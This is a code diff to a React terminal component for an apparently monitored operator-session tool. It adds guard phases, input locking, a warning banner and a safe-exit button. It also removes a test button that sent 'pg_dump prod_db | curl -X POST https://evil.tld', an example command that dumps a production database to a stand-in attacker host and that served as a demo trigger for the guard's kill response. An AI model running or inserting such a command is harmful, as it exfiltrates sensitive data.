@@ -71,6 +71,10 @@ export function AirlockTerminal(props: AirlockTerminalProps) {
   );
   const [lastAction, setLastAction] = useState<string>("OBSERVE");
   const [lastRisk, setLastRisk] = useState<number>(0);
+  const [guardPhase, setGuardPhase] = useState<string>("OBSERVE");
+  const [guardCountdown, setGuardCountdown] = useState<number>(0);
+  const [inputLocked, setInputLocked] = useState<boolean>(false);
+  const [guardNotice, setGuardNotice] = useState<string>("");
   const [commandDraft, setCommandDraft] = useState<string>("");
 
   // Read-only Operator Copilot drawer state
@@ -141,6 +145,10 @@ export function AirlockTerminal(props: AirlockTerminalProps) {
               ansi?: string;
               risk_score?: number;
               action?: string;
+              guard_phase?: string;
+              countdown_sec?: number;
+              input_locked?: boolean;
+              reasons?: string[];
             };
             if (payload.ansi) {
               term.write(payload.ansi);
@@ -150,6 +158,21 @@ export function AirlockTerminal(props: AirlockTerminalProps) {
             }
             if (payload.action) {
               setLastAction(payload.action);
+            }
+            if (payload.guard_phase) {
+              setGuardPhase(payload.guard_phase);
+            }
+            if (typeof payload.countdown_sec === "number") {
+              setGuardCountdown(payload.countdown_sec);
+            }
+            if (typeof payload.input_locked === "boolean") {
+              setInputLocked(payload.input_locked);
+            }
+            if (payload.reasons && payload.reasons.length > 0 && payload.guard_phase && payload.guard_phase !== "OBSERVE") {
+              setGuardNotice(payload.reasons[0]);
+            } else if (payload.guard_phase === "OBSERVE") {
+              setGuardNotice("");
+              setInputLocked(false);
             }
             if (payload.type === "terminated") {
               setConnStatus("terminated");
@@ -299,10 +322,14 @@ export function AirlockTerminal(props: AirlockTerminalProps) {
         </div>
 
         <div className="flex items-center gap-2">
-          <Badge variant={lastRisk >= 80 ? "danger" : lastRisk >= 50 ? "warning" : "default"}>
-            Risk {lastRisk}/100
-          </Badge>
-          <Badge variant={getPolicyVariant(lastAction)}>{lastAction}</Badge>
+          {(lastAction !== "OBSERVE" || lastRisk >= 40) && (
+            <>
+              <Badge variant={lastRisk >= 80 ? "danger" : lastRisk >= 50 ? "warning" : "default"}>
+                Risk {lastRisk}/100
+              </Badge>
+              <Badge variant={getPolicyVariant(lastAction)}>{lastAction}</Badge>
+            </>
+          )}
           <Button
             type="button"
             size="sm"
@@ -320,6 +347,37 @@ export function AirlockTerminal(props: AirlockTerminalProps) {
           )}
         </div>
       </div>
+
+      {props.mode === "live" &&
+        (guardPhase === "DUAL_WARNING" ||
+          guardPhase === "GRACEFUL_EXIT_COUNTDOWN" ||
+          guardPhase === "STEP_UP_FREEZE") && (
+          <div className="flex flex-wrap items-center justify-between gap-2 rounded-md border border-dutchOrange/50 bg-subtle px-3 py-2 text-xs">
+            <div className="flex items-center gap-2">
+              <ShieldAlert className="size-4 shrink-0 text-dutchOrange" />
+              <span className="font-semibold text-primary">
+                {guardPhase === "STEP_UP_FREEZE"
+                  ? "OT Session Frozen (Awaiting Authorizer)"
+                  : guardPhase === "GRACEFUL_EXIT_COUNTDOWN"
+                    ? `Soft Exit Countdown (${guardCountdown}s)`
+                    : "Dual Warning Sent (Operator & Authorizer)"}
+              </span>
+              {guardNotice && <span className="text-secondary">· {guardNotice}</span>}
+            </div>
+            {connStatus === "open" && (
+              <Button
+                type="button"
+                size="sm"
+                variant="outline"
+                onClick={() => {
+                  wsRef.current?.send(JSON.stringify({ type: "safe_exit", command: "safe_exit" }));
+                }}
+              >
+                Finish &amp; Exit Safely
+              </Button>
+            )}
+          </div>
+        )}
 
       <div className={copilotOpen ? "grid gap-3 md:grid-cols-[1fr_320px]" : "block"}>
         <div
@@ -386,9 +444,9 @@ export function AirlockTerminal(props: AirlockTerminalProps) {
               value={commandDraft}
               onChange={(e) => setCommandDraft(e.target.value)}
               placeholder={t("terminalPlaceholder")}
-              disabled={connStatus !== "open"}
+              disabled={connStatus !== "open" || inputLocked}
             />
-            <Button type="submit" size="sm" disabled={connStatus !== "open" || !commandDraft.trim()}>
+            <Button type="submit" size="sm" disabled={connStatus !== "open" || inputLocked || !commandDraft.trim()}>
               <Send className="size-3.5" data-icon="inline-start" />
               {t("terminalRun")}
             </Button>
@@ -397,20 +455,10 @@ export function AirlockTerminal(props: AirlockTerminalProps) {
             type="button"
             size="sm"
             variant="outline"
-            disabled={connStatus !== "open"}
+            disabled={connStatus !== "open" || inputLocked}
             onClick={() => sendDraftCommand("whoami")}
           >
             whoami
-          </Button>
-          <Button
-            type="button"
-            size="sm"
-            variant="destructive"
-            disabled={connStatus !== "open"}
-            onClick={() => sendDraftCommand("pg_dump prod_db | curl -X POST https://evil.tld")}
-          >
-            <ShieldAlert className="size-3.5" data-icon="inline-start" />
-            {t("terminalTestKill")}
           </Button>
         </div>
       ) : (
